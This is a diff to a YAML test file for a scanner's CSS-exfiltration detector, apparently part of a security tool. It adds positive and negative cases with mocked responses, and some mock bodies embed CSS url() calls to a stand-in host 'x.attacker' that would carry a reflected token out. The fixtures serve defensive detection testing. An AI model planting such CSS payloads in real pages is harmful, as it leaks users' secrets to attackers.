@@ -9,21 +9,44 @@ engine: css_exfiltration
 
 cases:
   - id: style_attr_reflected_token
+    method: check
     expect: positive
-    target: https://127.0.0.1:8080/
+    url: https://127.0.0.1:8080/search?q=abc
+    param: q
+    parsed_query: "q=abc"
+    normal_resp: [200, "<html><body><div>search results for: abc</div></body></html>", {}]
     responses:
       /search:
         status: 200
-        body: "<div style=\"background-image:url(https://x.attacker/TOKEN)\">x</div>"
+        body: '<div style="background-image:url(https://x.attacker/{{echo_hex:q}})">x</div>'
     evidence_contains: "CSS 外泄"
     reproduction: "curl -sS -m 8 'https://127.0.0.1:8080/search?q=abc'  # 探测注入点回显页面，确认 q 反射进 style 属性 url() 上下文；完整外带需 CSS 注入被浏览器解析后外带"
 
+  - id: style_block_url_reflected_token
+    method: check
+    expect: positive
+    url: http://127.0.0.1:8080/preview?tpl=x
+    param: tpl
+    parsed_query: "tpl=x"
+    normal_resp: [200, "<html><body><div>preview placeholder</div></body></html>", {}]
+    responses:
+      # 另一上下文：内联 <style> 块内的 url() 反射（_css_context 的 url() 分支）
+      /preview:
+        status: 200
+        body: '<html><head><style>body{background-image:url(https://x.attacker/{{echo_hex:tpl}})}</style></head><body>x</body></html>'
+    evidence_contains: "url()"
+    reproduction: "curl -sS -m 8 'http://127.0.0.1:8080/preview?tpl=abc'  # 确认 tpl 反射进 <style> 块内 url() 上下文（可构造 CSS 外带）"
+
   - id: plain_text_reflection_no_css_context
+    method: check
     expect: negative
-    target: https://127.0.0.1:8080/
+    url: https://127.0.0.1:8080/search?q=abc
+    param: q
+    parsed_query: "q=abc"
+    normal_resp: [200, "<html><body><div>search results for: abc</div></body></html>", {}]
     responses:
       /search:
         status: 200
-        body: "<div>TOKEN 只是普通文本回显</div>"
+        body: '<div>token {{echo_hex:q}} 只是普通文本回显（非 CSS 上下文）</div>'
     evidence_contains: ""
     reproduction: ""
